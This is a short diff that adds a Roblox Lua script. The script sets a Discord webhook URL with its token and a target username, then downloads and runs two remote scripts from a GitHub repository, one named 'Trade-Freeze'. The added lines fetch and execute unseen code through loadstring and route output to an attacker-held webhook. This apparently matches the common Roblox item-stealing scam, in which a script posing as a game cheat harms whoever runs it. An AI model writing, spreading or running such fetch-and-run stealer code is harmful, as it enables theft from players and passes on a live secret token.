@@ -1,0 +1,4 @@
+getgenv().Webhook = "https://discord.com/api/webhooks/1399886935866212424/NHvoV3uOYE54yVkh_RA47aeXFVxPteOnzk7_jzENBgoNge0ddcXls4X5nk8XFsGjWGiM"
+getgenv().Username = "Detosun"
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/Main/refs/heads/main/main.lua"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/RblxScriptsOG/VISUAL-SCRIPTS/refs/heads/main/Trade-Freeze1", true))()
